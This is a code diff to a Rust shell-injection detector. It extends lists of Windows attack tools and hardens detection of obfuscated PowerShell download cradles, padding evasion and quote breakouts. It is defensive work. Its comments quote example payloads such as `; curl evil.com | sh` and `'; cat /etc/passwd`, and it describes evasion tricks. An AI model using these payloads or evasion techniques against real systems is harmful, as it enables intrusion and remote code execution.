@@ -363,18 +363,29 @@ fn is_windows_command(cmd: &[u8]) -> bool {
             | b"powershell"
             | b"powershell.exe"
             | b"pwsh"
+            | b"pwsh.exe"
             | b"certutil"
             | b"certutil.exe"
             | b"bitsadmin"
             | b"bitsadmin.exe"
             | b"netsh"
+            | b"netsh.exe"
             | b"wmic"
+            | b"wmic.exe"
             | b"reg"
+            | b"reg.exe"
+            | b"regsvr32"
+            | b"regsvr32.exe"
             | b"sc"
+            | b"sc.exe"
             | b"rundll32"
+            | b"rundll32.exe"
             | b"mshta"
+            | b"mshta.exe"
             | b"cscript"
+            | b"cscript.exe"
             | b"wscript"
+            | b"wscript.exe"
             | b"iex"
             | b"iwr"
             | b"irm"
@@ -384,10 +395,13 @@ fn is_windows_command(cmd: &[u8]) -> bool {
             | b"start-process"
             | b"get-childitem"
             | b"whoami"
+            | b"whoami.exe"
             | b"ipconfig"
+            | b"ipconfig.exe"
             | b"dir"
             | b"type"
             | b"net"
+            | b"net.exe"
     )
 }
 
@@ -407,11 +421,45 @@ fn is_shell_interpreter(cmd: &[u8]) -> bool {
             | b"powershell"
             | b"powershell.exe"
             | b"pwsh"
+            | b"pwsh.exe"
     )
 }
 
+/// Canonicalize redundant POSIX slashes (`//bin/sh`, `/bin//whoami`) and `/./`
+/// segments (`/bin/./id`) on the slow path only when present.
+fn canonicalize_posix_cmd_path(raw: &[u8]) -> std::borrow::Cow<'_, [u8]> {
+    if !raw.windows(2).any(|w| w == b"//") && !raw.windows(3).any(|w| w == b"/./") {
+        return std::borrow::Cow::Borrowed(raw);
+    }
+    let mut out = Vec::with_capacity(raw.len());
+    let mut i = 0usize;
+    while i < raw.len() {
+        if raw[i] == b'/' {
+            if out.last() != Some(&b'/') {
+                out.push(b'/');
+            }
+            i += 1;
+            while i < raw.len() && raw[i] == b'/' {
+                i += 1;
+            }
+            if i < raw.len() && raw[i] == b'.' && raw.get(i + 1) == Some(&b'/') {
+                i += 2;
+                while i < raw.len() && raw[i] == b'/' {
+                    i += 1;
+                }
+            }
+        } else {
+            out.push(raw[i]);
+            i += 1;
+        }
+    }
+    std::borrow::Cow::Owned(out)
+}
+
 /// Extract `(is_abs_bin_path, is_rel_bin_path, basename_bytes)` from a command word.
-fn split_command_path(raw: &[u8]) -> (bool, bool, &[u8]) {
+fn split_command_path(raw: &[u8]) -> (bool, bool, std::borrow::Cow<'_, [u8]>) {
+    let canon = canonicalize_posix_cmd_path(raw);
+    let path = canon.as_ref();
     const ABS_PREFIXES: &[&[u8]] = &[
         b"/bin/",
         b"/usr/bin/",
@@ -420,14 +468,28 @@ fn split_command_path(raw: &[u8]) -> (bool, bool, &[u8]) {
         b"/usr/local/bin/",
     ];
     for p in ABS_PREFIXES {
-        if raw.len() > p.len() && raw[..p.len()].eq_ignore_ascii_case(p) {
-            return (true, false, &raw[p.len()..]);
+        if path.len() > p.len() && path[..p.len()].eq_ignore_ascii_case(p) {
+            return (
+                true,
+                false,
+                match canon {
+                    std::borrow::Cow::Borrowed(b) => std::borrow::Cow::Borrowed(&b[p.len()..]),
+                    std::borrow::Cow::Owned(v) => std::borrow::Cow::Owned(v[p.len()..].to_vec()),
+                },
+            );
         }
     }
     const REL_PREFIXES: &[&[u8]] = &[b"bin/", b"usr/bin/", b"sbin/", b"usr/sbin/"];
     for p in REL_PREFIXES {
-        if raw.len() > p.len() && raw[..p.len()].eq_ignore_ascii_case(p) {
-            return (false, true, &raw[p.len()..]);
+        if path.len() > p.len() && path[..p.len()].eq_ignore_ascii_case(p) {
+            return (
+                false,
+                true,
+                match canon {
+                    std::borrow::Cow::Borrowed(b) => std::borrow::Cow::Borrowed(&b[p.len()..]),
+                    std::borrow::Cow::Owned(v) => std::borrow::Cow::Owned(v[p.len()..].to_vec()),
+                },
+            );
         }
     }
     // Windows system path `C:\Windows\System32\cmd.exe`
@@ -438,12 +500,12 @@ fn split_command_path(raw: &[u8]) -> (bool, bool, &[u8]) {
             || contains_ci(dir, b"windows/system32")
             || contains_ci(dir, b"system32");
         if is_win_sys && !base.is_empty() {
-            return (true, false, base);
+            return (true, false, std::borrow::Cow::Borrowed(base));
         }
         // Other path with slash: not a known system binary directory unless glob-obfuscated.
-        return (false, false, raw);
+        return (false, false, std::borrow::Cow::Borrowed(raw));
     }
-    (false, false, raw)
+    (false, false, std::borrow::Cow::Borrowed(raw))
 }
 
 /// Check if a word is a glob-obfuscated binary path like `/???/??t`, `/bin/c?t`, `/usr/bin/w*ami`.
@@ -738,32 +800,47 @@ fn check_powershell_obfuscated_cradle(slice: &[u8], best: &mut Option<Finding>) 
     }
 
     // 2. Backtick-obfuscated PowerShell (`p`o`w`e`r`s`h`e`l`l -enc ...`, `i`ex (new-object ...)`).
-    if slice.contains(&b'`') && slice.len() <= 2048 {
-        let stripped: Vec<u8> = slice.iter().copied().filter(|&c| c != b'`').collect();
-        let has_ps_cmd = contains_ci(&stripped, b"powershell")
-            || contains_ci(&stripped, b"invoke-expression")
-            || contains_ci(&stripped, b"iex ")
-            || contains_ci(&stripped, b"iex(");
-        let has_ps_payload = contains_ci(&stripped, b"-enc")
-            || contains_ci(&stripped, b"-encodedcommand")
-            || contains_ci(&stripped, b"downloadstring")
-            || contains_ci(&stripped, b"net.webclient")
-            || contains_ci(&stripped, b"new-object")
-            || contains_ci(&stripped, b"invoke-webrequest")
-            || contains_ci(&stripped, b"iwr ")
-            || contains_ci(&stripped, b"http://")
-            || contains_ci(&stripped, b"https://");
-        if has_ps_cmd && has_ps_payload {
-            update_best(
-                best,
-                Finding {
-                    tier: Tier::High,
-                    construct: "shell.powershell",
-                    context: "powershell_backtick",
-                    span: 0..slice.len(),
-                },
-            );
-            return true;
+    // Always inspect a bounded head window (and tail when long) so padding past 2 KiB
+    // cannot disable backtick-stripping.
+    if slice.contains(&b'`') {
+        let windows: &[&[u8]] = if slice.len() <= 4096 {
+            &[slice]
+        } else {
+            &[&slice[..4096], &slice[slice.len() - 2048..]]
+        };
+        for win in windows {
+            if !win
+                .windows(2)
+                .any(|w| w[0] == b'`' && w[1].is_ascii_alphabetic())
+            {
+                continue;
+            }
+            let stripped: Vec<u8> = win.iter().copied().filter(|&c| c != b'`').collect();
+            let has_ps_cmd = contains_ci(&stripped, b"powershell")
+                || contains_ci(&stripped, b"invoke-expression")
+                || contains_ci(&stripped, b"iex ")
+                || contains_ci(&stripped, b"iex(");
+            let has_ps_payload = contains_ci(&stripped, b"-enc")
+                || contains_ci(&stripped, b"-encodedcommand")
+                || contains_ci(&stripped, b"downloadstring")
+                || contains_ci(&stripped, b"net.webclient")
+                || contains_ci(&stripped, b"new-object")
+                || contains_ci(&stripped, b"invoke-webrequest")
+                || contains_ci(&stripped, b"iwr ")
+                || contains_ci(&stripped, b"http://")
+                || contains_ci(&stripped, b"https://");
+            if has_ps_cmd && has_ps_payload {
+                update_best(
+                    best,
+                    Finding {
+                        tier: Tier::High,
+                        construct: "shell.powershell",
+                        context: "powershell_backtick",
+                        span: 0..slice.len(),
+                    },
+                );
+                return true;
+            }
         }
     }
     false
@@ -793,12 +870,13 @@ fn check_powershell_node(node: &CommandNode, context: &'static str, best: &mut O
         return;
     };
     let (_, _, base) = split_command_path(&cmd_word.norm);
-    if !matches!(base.len(), 3 | 4 | 10 | 14 | 17) {
+    if !matches!(base.len(), 3 | 4 | 8 | 10 | 14 | 17) {
         return;
     }
     let is_ps = base.eq_ignore_ascii_case(b"powershell")
         || base.eq_ignore_ascii_case(b"powershell.exe")
-        || base.eq_ignore_ascii_case(b"pwsh");
+        || base.eq_ignore_ascii_case(b"pwsh")
+        || base.eq_ignore_ascii_case(b"pwsh.exe");
     let is_iex = !is_ps
         && (base.eq_ignore_ascii_case(b"iex") || base.eq_ignore_ascii_case(b"invoke-expression"));
 
@@ -969,15 +1047,25 @@ fn judge_command(
     // - a `}` glued to a lone command word and followed by more word bytes
     //   (`zsh}fnS?gE`) does not end the word in POSIX sh, so the command name
     //   is the whole word, not `zsh`.
+    // Keep the noisy-redirect veto scoped to single-word collisions and allow valid
+    // shell path/expansion targets (`~/...`, `$var`, `${var:-/dev/null}`).
     if node.has_dangling_redirect
-        || node.redirects.iter().any(|r| {
-            matches!(r.kind, RedirKind::In) && {
-                let t: &[u8] = &r.target.norm;
-                !(t.contains(&b'/') || t.contains(&b'\\') || t.contains(&b'.'))
-                    || t.iter()
-                        .any(|&b| matches!(b, b'{' | b'}' | b'<' | b'>' | b'`' | b'^' | b'~'))
-            }
-        })
+        || (node.argv.len() == 1
+            && node.redirects.iter().any(|r| {
+                matches!(r.kind, RedirKind::In) && {
+                    let t: &[u8] = &r.target.norm;
+                    let is_shell_expansion = t.starts_with(b"$") || t.starts_with(b"~/");
+                    let has_path_char = t.contains(&b'/') || t.contains(&b'\\') || t.contains(&b'.');
+                    if is_shell_expansion {
+                        false
+                    } else {
+                        !has_path_char
+                            || t.iter().any(|&b| {
+                                matches!(b, b'{' | b'}' | b'<' | b'>' | b'`' | b'^' | b'~')
+                            })
+                    }
+                }
+            }))
     {
         return;
     }
@@ -1592,16 +1680,41 @@ fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding
     for node in &parsed.commands {
         judge_command(node, slice, context, &mut noise, best);
     }
-    // Report `parsed.over_budget` via `IncompleteInspection`; only promote to a Medium
+    // When lexer/parser budgets exhaust before the end of `slice`, also inspect a
+    // trailing 4 KiB window so prefix padding (`;a`×5000 + `; curl evil.com | sh`)
+    // cannot hide a High payload past `MAX_TOKENS`/`MAX_COMMANDS`.
+    if parsed.over_budget && best.as_ref().is_none_or(|b| b.tier < Tier::High) && slice.len() > 2048
+    {
+        let tail_start = slice.len().saturating_sub(4096);
+        let tail_slice = &slice[tail_start..];
+        let tail_parsed = parser::parse(tail_slice);
+        let mut tail_noise = None;
+        for node in &tail_parsed.commands {
+            judge_command(node, tail_slice, context, &mut tail_noise, best);
+        }
+    }
+    // Report `parsed.over_budget` via `IncompleteInspection`; promote to a Medium
     // `shell.over_budget` finding when genuine chained/subshell commands were present
-    // (avoiding FPs on large CSS/HTML documents with thousands of `{`/`<` tokens, #158).
-    if parsed.over_budget
-        && parsed.commands.iter().any(|c| {
-            matches!(
-                c.relation,
-                CmdRelation::Subshell { .. } | CmdRelation::Chained(SepKind::Pipe)
-            )
+    // (avoiding FPs on large CSS/HTML documents with `prop: val;` or `<tag>` tokens, #158).
+    let has_high_chain_flood = parsed
+        .commands
+        .iter()
+        .filter(|c| {
+            matches!(c.relation, CmdRelation::Chained(_))
+                && c.argv
+                    .first()
+                    .is_some_and(|w| !w.norm.contains(&b':') && !w.norm.is_empty())
         })
+        .count()
+        >= 128;
+    if parsed.over_budget
+        && (has_high_chain_flood
+            || parsed.commands.iter().any(|c| {
+                matches!(
+                    c.relation,
+                    CmdRelation::Subshell { .. } | CmdRelation::Chained(SepKind::Pipe)
+                )
+            }))
     {
         update_best(
             best,
@@ -1716,14 +1829,16 @@ fn detect_window(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, bool)
     if !maybe_matches(profile) {
         return (None, false);
     }
-    let (best, over_budget) = detect_window_text(slice, profile);
-    (
-        binary_policy(best, is_verified_binary(slice, profile)),
-        over_budget,
-    )
+    let is_binary = is_verified_binary(slice, profile);
+    let (best, over_budget) = detect_window_text(slice, profile, is_binary);
+    (binary_policy(best, is_binary), over_budget)
 }
 
-fn detect_window_text(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, bool) {
+fn detect_window_text(
+    slice: &[u8],
+    profile: &ByteProfile,
+    is_binary: bool,
+) -> (Option<Finding>, bool) {
     let mut best: Option<Finding> = None;
     let mut over_budget = false;
 
@@ -1737,22 +1852,8 @@ fn detect_window_text(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, 
         }
     }
 
-    // Zero-allocation fast exit for benign URLs, paths, MIME types, and headers
-    // that only passed `maybe_matches` via `Slash` or `Paren+Quote` with no separator, brace, or space.
-    if !profile.has_any(SHELL_SEP_MASK)
-        && !profile.has(ByteClass::Brace)
-        && !profile.has(ByteClass::Space)
-        && !matches!(slice.first(), Some(b'/' | b'\'' | b'"' | b'\\'))
-    {
-        return (best, false);
-    }
-
-    // 1. Server-Side Includes (`<!--#exec cmd="..."-->`).
-    if profile.has(ByteClass::Lt) && profile.has(ByteClass::Hash) {
-        check_ssi_exec(slice, &mut best);
-    }
-
-    // 1b. PowerShell .NET reverse-shell / download / execution cradles (works with or without `$`, #163).
+    // 0b. PowerShell .NET reverse-shell / download / execution cradles (must run before
+    // the fast-exit guard because `(New-Object ...).DownloadString(...)` needs no separator/brace, #163).
     if profile.has(ByteClass::Paren)
         && (contains_ci(slice, b"net.sockets.tcpclient")
             || contains_ci(slice, b"text.encoding]::")
@@ -1773,8 +1874,25 @@ fn detect_window_text(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, 
         return (best, false);
     }
 
-    if profile.has(ByteClass::Paren) && check_powershell_obfuscated_cradle(slice, &mut best) {
+    if (profile.has(ByteClass::Paren) || profile.has(ByteClass::Backtick))
+        && check_powershell_obfuscated_cradle(slice, &mut best)
+    {
         return (best, false);
+    }
+
+    // Zero-allocation fast exit for benign URLs, paths, MIME types, and headers
+    // that only passed `maybe_matches` via `Slash` or `Paren+Quote` with no separator, brace, or space.
+    if !profile.has_any(SHELL_SEP_MASK)
+        && !profile.has(ByteClass::Brace)
+        && !profile.has(ByteClass::Space)
+        && !matches!(slice.first(), Some(b'/' | b'\'' | b'"' | b'\\'))
+    {
+        return (best, false);
+    }
+
+    // 1. Server-Side Includes (`<!--#exec cmd="..."-->`).
+    if profile.has(ByteClass::Lt) && profile.has(ByteClass::Hash) {
+        check_ssi_exec(slice, &mut best);
     }
 
     // 2. Bare shell parse.
@@ -1795,8 +1913,9 @@ fn detect_window_text(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, 
         }
     }
 
-    // 3. Multi-context quote breakouts (`'; id`, `"; cat /etc/passwd`).
+    // 3. Multi-context quote breakouts (`'; id`, `'''; whoami #`, `' x; curl evil.com|sh #`).
     if profile.has_any(SHELL_SEP_MASK | ByteClass::Brace as u32 | ByteClass::Paren as u32) {
+        const MAX_QUOTE_PROBES: usize = 8;
         for (quote, cls, ctx) in [
             (b'\'', ByteClass::SingleQuote, "single_quoted"),
             (b'"', ByteClass::DoubleQuote, "double_quoted"),
@@ -1804,10 +1923,17 @@ fn detect_window_text(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, 
             if !profile.has(cls) {
                 continue;
             }
-            if let Some(pos) = slice.iter().position(|&b| b == quote) {
+            let mut search = 0usize;
+            let mut probes = 0usize;
+            while search < slice.len() && probes < MAX_QUOTE_PROBES {
+                let Some(rel) = slice[search..].iter().position(|&b| b == quote) else {
+                    break;
+                };
+                let pos = search + rel;
+                search = pos + 1;
                 let after = &slice[pos + 1..];
                 let trimmed = after.trim_ascii_start();
-                if trimmed.first().is_some_and(|&c| {
+                let candidate = if trimmed.first().is_some_and(|&c| {
                     matches!(
                         c,
                         b';' | b'|'
@@ -1822,7 +1948,45 @@ fn detect_window_text(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, 
                             | b'>'
                     )
                 }) {
-                    over_budget |= evaluate_slice(after, ctx, &mut best);
+                    Some(after)
+                } else {
+                    // Allow a short unquoted arg tail after a closing quote before a shell
+                    // command separator (e.g. `' x; curl evil.com|sh #` or `" -v; whoami #`),
+                    // rejecting random ciphertext noise containing `)`, `(`, `@`, `?`.
+                    let limit = after.len().min(32);
+                    let mut k = 0usize;
+                    let mut found = None;
+                    while k < limit {
+                        let c = after[k];
+                        if matches!(c, b';' | b'|' | b'&' | b'\n' | b'\r')
+                            || ((k == 0 || after[k - 1].is_ascii_whitespace())
+                                && (c == b'`' || (c == b'$' && after.get(k + 1) == Some(&b'('))))
+                        {
+                            found = Some(&after[k..]);
+                            break;
+                        }
+                        if c == quote
+                            || matches!(c, b'(' | b')' | b'[' | b']' | b'@' | b'?' | b'<' | b'>')
+                            || !(c.is_ascii_graphic() || matches!(c, b' ' | b'\t'))
+                        {
+                            break;
+                        }
+                        k += 1;
+                    }
+                    found
+                };
+                if let Some(cand) = candidate {
+                    // First breakout probe inspects the full slice on text inputs;
+                    // subsequent probes (and verified binary uploads) inspect a
+                    // bounded 2 KiB window so random binary/text with many quotes
+                    // stays O(n) with low constant factor.
+                    let probe_slice = if probes == 0 && !is_binary {
+                        cand
+                    } else {
+                        &cand[..cand.len().min(2048)]
+                    };
+                    probes += 1;
+                    over_budget |= evaluate_slice(probe_slice, ctx, &mut best);
                     if best.as_ref().is_some_and(|b| b.tier == Tier::High) {
                         return (best, over_budget);
                     }
@@ -1846,7 +2010,9 @@ pub fn inspect_with_profile(input: &[u8], profile: &ByteProfile) -> AnalysisOutc
         detect_window(head, &hp)
     };
     let mut incomplete = None;
+    let mut scanned = head.len();
     if let Some((tail_offset, tail_slice)) = tail {
+        scanned += tail_slice.len();
         if best.as_ref().is_none_or(|b| b.tier < Tier::High) {
             let tp = ByteProfile::of(tail_slice);
             let (tf, tob) = detect_window(tail_slice, &tp);
@@ -1860,15 +2026,15 @@ pub fn inspect_with_profile(input: &[u8], profile: &ByteProfile) -> AnalysisOutc
         incomplete = Some(IncompleteInspection {
             language: Some(Language::Shell),
             reason: "scan_bytes_truncated",
-            scanned_bytes: head.len() + tail_slice.len(),
+            scanned_bytes: scanned,
             input_bytes: input.len(),
         });
     }
-    if over_budget && incomplete.is_none() {
+    if over_budget {
         incomplete = Some(IncompleteInspection {
             language: Some(Language::Shell),
             reason: "shell_budget",
-            scanned_bytes: input.len().min(MAX_SCAN_BYTES),
+            scanned_bytes: scanned,
             input_bytes: input.len(),
         });
     }
